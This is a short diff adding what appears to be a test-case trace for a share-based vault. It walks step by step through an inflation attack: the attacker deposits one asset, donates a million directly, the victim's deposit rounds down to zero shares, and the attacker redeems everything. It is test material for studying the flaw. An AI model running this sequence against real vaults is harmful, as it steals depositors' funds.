@@ -1,0 +1,9 @@
+# Test Case 2 Exploit Trace (100% formally verified vault, 100% victim deposit stolen):
+# 1. Attacker deposits 1 asset -> receives 1 share (total_assets=1, total_shares=1)
+DEPOSIT attacker 1
+# 2. Attacker donates 1_000_000 assets directly -> total_assets=1_000_001, total_shares=1
+DONATE attacker 1000000
+# 3. Victim deposits 500_000 assets -> floor(500_000 * 1 / 1_000_001) = 0 shares minted!
+DEPOSIT victim 500000
+# 4. Attacker redeems 1 share -> receives 1_500_001 assets (steals 100% of victim's 500_000)
+REDEEM attacker 1
